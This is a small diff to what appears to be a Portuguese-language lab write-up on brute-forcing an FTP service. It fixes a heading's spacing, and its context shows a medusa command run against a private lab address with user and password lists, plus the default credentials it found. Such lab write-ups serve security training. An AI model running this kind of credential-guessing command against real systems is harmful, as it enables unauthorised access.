@@ -61,7 +61,7 @@ Verificação de Conectividade
 ## Execução do Ataque
 - medusa -h 192.168.56.102 -U users.txt -P passwords.txt -M ftp -t 6
 
-##Resultado
+## Resultado
 
   Credenciais válidas encontradas:
   - msfadmin : msfadmin
